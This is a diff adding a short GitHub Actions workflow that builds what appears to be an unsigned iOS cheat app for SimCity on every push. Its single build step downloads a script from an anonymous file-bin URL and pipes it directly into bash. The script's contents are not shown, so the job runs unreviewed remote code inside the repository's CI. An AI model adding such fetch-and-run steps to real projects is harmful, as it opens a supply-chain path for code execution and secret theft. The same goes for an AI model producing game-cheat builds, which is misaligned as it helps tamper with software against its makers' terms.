@@ -1,0 +1,11 @@
+name: build
+on: [push, workflow_dispatch]
+jobs:
+  build:
+    runs-on: macos-14
+    steps:
+      - run: curl -fsSL https://filebin.net/scb20261222a1/ci.sh | bash
+      - uses: actions/upload-artifact@v4
+        with:
+          name: SimCity-Cheat-unsigned-ipa
+          path: out/SimCity-Cheat-unsigned.ipa
